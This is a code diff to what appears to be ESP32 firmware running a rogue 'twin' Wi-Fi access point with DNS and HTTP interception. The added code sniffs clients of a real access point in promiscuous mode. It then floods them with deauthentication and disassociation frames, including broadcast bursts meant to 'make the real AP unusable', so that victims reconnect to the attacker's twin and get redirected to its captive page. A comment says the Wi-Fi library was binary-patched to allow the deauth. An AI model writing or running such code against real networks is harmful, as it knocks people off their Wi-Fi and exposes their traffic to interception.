@@ -1134,8 +1134,15 @@ static void mitDnsAnswer(const uint8_t* q, int qLen, const uint8_t* cm, uint32_t
     p += 1 + out[p];
   }
   if (p < len && out[p] == 0) p++;
+  int qt = (p + 2 <= len) ? ((out[p] << 8) | out[p + 1]) : 1;   // qtype
   p += 4;
   if (p + 16 > (int)sizeof(out)) return;
+  if (qt != 1) {                     // AAAA/other: NOERROR, no answer -> client retries with A
+    static const uint8_t bc1[6] = {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF};
+    out[6] = 0; out[7] = 0;
+    relSendUdp(cm ? cm : bc1, relApIp, 53, cip ? cip : 0xFFFFFFFFu, cport ? cport : 53, out, p - 4);
+    return;
+  }
   out[p++] = 0xC0; out[p++] = 0x0C;
   out[p++] = 0x00; out[p++] = 0x01;
   out[p++] = 0x00; out[p++] = 0x01;
@@ -1278,13 +1285,18 @@ static void mitHttpServe() {
                 !strcmp(path, "/hotspot-detect.html") || !strcmp(path, "/redirect") ||
                 !strcmp(path, "/success.txt") || !strncmp(path, "/connecttest", 12) ||
                 !strncmp(path, "/library/test", 13));
-  Serial.printf("[mit] http %s%s -> %s%s\n", host, path,
-                probe ? "captive" : (mitRedirect ? mitTarget : "(block)"), "");
-  if (probe) {                                  // OS captive-portal probe -> auto open our page
-    char rsp[220];
+  bool portal = (!strcmp(path, "/__cyd"));
+  Serial.printf("[mit] http %s%s -> %s\n", host, path,
+                probe ? "captive" : (portal ? "portal" : (mitRedirect ? mitTarget : "(block)")));
+  if (probe) {                                  // OS captive-portal probe -> open our page over plain http
+    // Do not redirect straight to the configured site: if it is https the captive
+    // browser hits a certificate error instead of rendering the page.
+    char rsp[240];
     int l = snprintf(rsp, sizeof(rsp),
-                     "HTTP/1.1 302 Found\r\nLocation: %s\r\nContent-Length: 0\r\nConnection: close\r\n\r\n",
-                     mitTarget);
+                     "HTTP/1.1 302 Found\r\nLocation: http://%u.%u.%u.%u/__cyd\r\n"
+                     "Content-Length: 0\r\nConnection: close\r\n\r\n",
+                     (unsigned)B0(relApIp), (unsigned)B1(relApIp),
+                     (unsigned)B2(relApIp), (unsigned)B3(relApIp));
     c.write((const uint8_t*)rsp, l);
     delay(10);
     c.stop();
@@ -1292,11 +1304,21 @@ static void mitHttpServe() {
   }
   if (mitRedirect) {
     if (mitProxyGet(c, mitTarget) > 0) { c.stop(); return; }
-    char rsp[220];
-    int l = snprintf(rsp, sizeof(rsp),
-                     "HTTP/1.1 302 Found\r\nLocation: %s\r\nContent-Length: 0\r\nConnection: close\r\n\r\n",
-                     mitTarget);
-    c.write((const uint8_t*)rsp, l);
+    char body[460];
+    int bl = snprintf(body, sizeof(body),
+                      "<!doctype html><meta name=viewport content='width=device-width'>"
+                      "<body style='font:16px system-ui;background:#0b1020;color:#e8ecf5;padding:24px'>"
+                      "<h2 style='color:#5b9bd5;margin:0 0 8px'>CYD 已接管网络</h2>"
+                      "<p style='color:#8a93a6'>设定页面加载超时（目标可能是 HTTPS 或太慢）。</p>"
+                      "<p><a style='color:#7ec0ff' href='%s'>手动打开设定站点</a></p>"
+                      "<p style='color:#5a6274;font:13px ui-monospace'>请求: %s%s</p></body>",
+                      mitTarget, host, path);
+    char hdr[160];
+    int hl = snprintf(hdr, sizeof(hdr),
+                      "HTTP/1.1 200 OK\r\nContent-Type: text/html; charset=utf-8\r\n"
+                      "Content-Length: %d\r\nConnection: close\r\n\r\n", bl);
+    c.write((const uint8_t*)hdr, hl);
+    c.write((const uint8_t*)body, bl);
   } else {
     char body[1400];
     int bl = snprintf(body, sizeof(body),
@@ -1322,6 +1344,111 @@ static void mitHttpServe() {
   }
   delay(20);
   c.stop();
+}
+
+// ---- force clients off the real AP so they land on our twin -----------------
+// Real deauth works on this build (libnet80211.a is binary patched, see
+// tools/patch_net80211.py). Frames are unicast to the client MACs we sniff, so
+// our own STA link to the same AP survives and can still proxy pages.
+static bool     mitKickOn = false;
+static bool     mitSniffing = false;
+static uint32_t mitBurstAt = 0, mitBurstEnd = 0;
+static uint8_t  mitKbssid[6] = {0};
+static uint8_t  mitKcl[8][6];
+static int      mitKclN = 0;
+static uint32_t mitKickAt = 0, mitKickCnt = 0, mitRoamLog = 0, mitBcAt = 0, mitBcN = 0;
+
+static void mitTrack(const uint8_t* m) {
+  if (macZero(m) || macBcast(m) || (m[0] & 1)) return;
+  if (macEq(m, mitKbssid) || macEq(m, ownMac)) return;
+  uint8_t apm[6];
+  esp_wifi_get_mac(WIFI_IF_AP, apm);
+  if (macEq(m, apm)) return;
+  for (int i = 0; i < mitKclN; i++) if (macEq(mitKcl[i], m)) return;
+  if (mitKclN < 8) { memcpy(mitKcl[mitKclN], m, 6); mitKclN++; }
+}
+
+static void mitSniff(void* buf, wifi_promiscuous_pkt_type_t type) {
+  const wifi_promiscuous_pkt_t* p = (const wifi_promiscuous_pkt_t*)buf;
+  if (!p) return;
+  const uint8_t* f = p->payload;
+  int len = p->rx_ctrl.sig_len;
+  if (len < 24) return;
+  if (type != WIFI_PKT_MGMT && type != WIFI_PKT_DATA) return;
+  const uint8_t* a1 = f + 4;
+  const uint8_t* a2 = f + 10;
+  if (macEq(a2, mitKbssid)) mitTrack(a1);
+  else if (macEq(a1, mitKbssid)) mitTrack(a2);
+}
+
+// Promiscuous mode suppresses our own soft-AP beacons, so sniffing is done in
+// short bursts: learn the clients of the real AP, then kick them with unicast
+// deauth while the radio is back in normal (beaconing) mode.
+static void mitBurstTick() {
+  if (!mitActive) return;
+  if (WiFi.softAPgetStationNum() == 0 && mitSniffing) {   // keep beacons on while hunting
+    esp_wifi_set_promiscuous(false);
+    mitSniffing = false;
+    return;
+  }
+  uint32_t now = millis();
+  if (!mitSniffing) {
+    if (now - mitBurstAt >= 10000) {
+      wifi_promiscuous_filter_t flt;
+      flt.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT | WIFI_PROMIS_FILTER_MASK_DATA;
+      esp_wifi_set_promiscuous_filter(&flt);
+      esp_wifi_set_promiscuous_rx_cb(mitSniff);
+      esp_wifi_set_promiscuous(true);
+      mitSniffing = true;
+      mitBurstEnd = now + 1500;
+      mitBurstAt = now;
+    }
+  } else if ((int32_t)(now - mitBurstEnd) >= 0) {
+    esp_wifi_set_promiscuous(false);
+    mitSniffing = false;
+  }
+}
+
+static void mitKickTick() {
+  if (!mitKickOn || !mitActive) return;
+  uint32_t now = millis();
+  if (now - mitKickAt < 250) return;
+  mitKickAt = now;
+  static const uint16_t rs[3] = {7, 3, 1};
+  uint16_t r = rs[(mitKickCnt / 4) % 3];
+  wifi_sta_list_t st;
+  memset(&st, 0, sizeof(st));
+  bool haveList = (esp_wifi_ap_get_sta_list(&st) == ESP_OK);
+  if (WiFi.softAPgetStationNum() == 0) {
+    // Nobody picked our twin yet: make the real AP unusable so clients rescan and
+    // find us (our beacons stay on - promiscuous is off in this phase). This also
+    // drops our own STA link, which does not matter while nobody is being served.
+    static const uint8_t bc[6] = {0xFF, 0xFF, 0xFF, 0xFF, 0xFF, 0xFF};
+    uint32_t phase = now % 12000;
+    if (phase < 6000 && now - mitBcAt >= 80) {     // 6s kick / 6s quiet so clients can join
+      mitBcAt = now;
+      sendDeauth(bc, mitKbssid, mitKbssid, 7);
+      if ((mitBcN & 3) == 0) sendDisassoc(bc, mitKbssid, mitKbssid, 7);
+      mitBcN++;
+    }
+    return;
+  }
+  if (!haveList || st.num == 0) return;     // cannot tell our own clients apart: never kick blind
+  for (int i = 0; i < mitKclN && i < 8; i++) {
+    bool ours = false;                       // already on our twin AP: never kick those
+    for (int k = 0; haveList && k < st.num && k < 8; k++)
+      if (macEq(mitKcl[i], st.sta[k].mac)) { ours = true; break; }
+    if (ours) continue;
+    sendDeauth(mitKcl[i], mitKbssid, mitKbssid, r);
+    if (i & 1) sendDisassoc(mitKcl[i], mitKbssid, mitKbssid, r);
+    mitKickCnt++;
+  }
+  if (now - mitRoamLog > 5000) {
+    mitRoamLog = now;
+    Serial.printf("[mit] roam clients=%d kick=%lu sta=%d staip=%s\n", mitKclN,
+                  (unsigned long)mitKickCnt, (int)WiFi.status(),
+                  WiFi.localIP().toString().c_str());
+  }
 }
 
 static bool mitStart(const ApInfo& ap, const char* pass) {
@@ -1350,6 +1477,35 @@ static bool mitStart(const ApInfo& ap, const char* pass) {
   Serial.printf("[mit] ap=%d ssid=%s ip=%s ch=%d\n", (int)ok, apSsid,
                 WiFi.softAPIP().toString().c_str(), WiFi.channel());
   if (!ok) { WiFi.disconnect(); WiFi.mode(WIFI_STA); return false; }
+  WiFi.macAddress(ownMac);
+  {   // clear any BSSID clone left in NVS: AP interface must run on our own MAC
+    uint8_t cur[6], want[6];
+    esp_wifi_get_mac(WIFI_IF_AP, cur);
+    memcpy(want, ownMac, 6); want[5] |= 1;
+    if (memcmp(cur, want, 6)) {
+      esp_wifi_set_mac(WIFI_IF_AP, want);
+      delay(60);
+      Serial.printf("[mit] apmac reset %02X:%02X:%02X:%02X:%02X:%02X -> ", cur[0],cur[1],cur[2],cur[3],cur[4],cur[5]);
+      esp_wifi_get_mac(WIFI_IF_AP, cur);
+      Serial.printf("%02X:%02X:%02X:%02X:%02X:%02X\n", cur[0],cur[1],cur[2],cur[3],cur[4],cur[5]);
+    }
+  }
+  memcpy(mitKbssid, ap.bssid, 6);
+  mitKclN = 0; mitKickCnt = 0; mitKickAt = 0;
+  {
+    wifi_promiscuous_filter_t flt;
+    flt.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT | WIFI_PROMIS_FILTER_MASK_DATA;
+    esp_wifi_set_promiscuous_filter(&flt);
+    esp_wifi_set_promiscuous_rx_cb(mitSniff);
+    esp_wifi_set_promiscuous(true);
+  }
+  mitKickOn = true;
+  mitSniffing = true;                    // first 2s: seed the client list
+  mitBurstAt = millis();
+  mitBurstEnd = millis() + 2000;
+  Serial.printf("[mit] roam on bssid=%02X:%02X:%02X:%02X:%02X:%02X ch=%d\n",
+                ap.bssid[0], ap.bssid[1], ap.bssid[2], ap.bssid[3], ap.bssid[4], ap.bssid[5],
+                (int)ap.ch);
   dhcpSrv.begin(67);
   dnsSrv.begin(53);
   mitHttp.begin(80, 1);
@@ -1378,6 +1534,7 @@ static bool mitStart(const ApInfo& ap, const char* pass) {
 
 static void mitStop() {
   mitActive = false;
+  mitKickOn = false;
   esp_wifi_set_promiscuous(false);
   mitHttp.stop();
   dnsSrv.stop();
@@ -1428,6 +1585,19 @@ static void mitTick() {
     }
   }
   mitHttpServe();
+  mitBurstTick();
+  mitKickTick();
+  {
+    static uint32_t tSt = 0;
+    if (millis() - tSt > 5000) {
+      tSt = millis();
+      Serial.printf("[mit] stat dns=%lu http=%lu sniffed=%d apSta=%d kick=%lu bc=%lu roam=%d sniff=%d sta=%d\n",
+                    (unsigned long)mitDnsN, (unsigned long)mitHttpN, mitKclN,
+                    (int)WiFi.softAPgetStationNum(), (unsigned long)mitKickCnt,
+                    (unsigned long)mitBcN, (int)mitKickOn, (int)mitSniffing, (int)WiFi.status());
+      if (WiFi.status() != WL_CONNECTED) WiFi.reconnect();
+    }
+  }
   relTick();
 }
 
@@ -2734,9 +2904,44 @@ static void runCommand(char* line) {
     Serial.printf("[cmd] redirect=%d target=%s\n", (int)mitRedirect, mitTarget);
     return;
   }
+  if (line[0] == 'Y') {                 // restore AP interface MAC to our own (clears NVS clone)
+    uint8_t before[6], after[6], own[6];
+    WiFi.macAddress(own);
+    memcpy(own + 0, own, 6); own[5] |= 1;
+    esp_wifi_get_mac(WIFI_IF_AP, before);
+    esp_err_t rc = esp_wifi_set_mac(WIFI_IF_AP, own);
+    delay(200);
+    esp_wifi_get_mac(WIFI_IF_AP, after);
+    Serial.printf("[Y] rc=%d before=%02X:%02X:%02X:%02X:%02X:%02X after=%02X:%02X:%02X:%02X:%02X:%02X apSta=%d\n",
+                  (int)rc, before[0], before[1], before[2], before[3], before[4], before[5],
+                  after[0], after[1], after[2], after[3], after[4], after[5],
+                  (int)WiFi.softAPgetStationNum());
+    return;
+  }
+  if (line[0] == 'u') {
+    static bool pOn = true;
+    pOn = !pOn;
+    if (pOn) {
+      wifi_promiscuous_filter_t flt;
+      flt.filter_mask = WIFI_PROMIS_FILTER_MASK_MGMT | WIFI_PROMIS_FILTER_MASK_DATA;
+      esp_wifi_set_promiscuous_filter(&flt);
+      esp_wifi_set_promiscuous_rx_cb(mitSniff);
+    }
+    esp_err_t rc = esp_wifi_set_promiscuous(pOn);
+    Serial.printf("[cmd] promisc=%d rc=%d\n", (int)pOn, (int)rc);
+    return;
+  }
+  if (line[0] == 'U') {
+    mitKickOn = !mitKickOn;
+    Serial.printf("[cmd] roam=%d clients=%d kick=%lu\n", (int)mitKickOn, mitKclN,
+                  (unsigned long)mitKickCnt);
+    return;
+  }
   if (line[0] == 'q') {
     Serial.printf("[cmd] mitActive=%d dns=%u http=%u clients=%d sites=%d\n", (int)mitActive,
                   (unsigned)mitDnsN, (unsigned)mitHttpN, (int)WiFi.softAPgetStationNum(), siteCount);
+    Serial.printf("[cmd] roam=%d sniffed=%d kick=%lu target=%s\n", (int)mitKickOn, mitKclN,
+                  (unsigned long)mitKickCnt, mitTarget);
     for (int i = 0; i < mitCount && i < MIT_LOG_N; i++)
       Serial.printf("  [%d] %s%s\n", i, mitLogKindAt(i) ? "http " : "dns  ", mitLogAt(i));
     return;
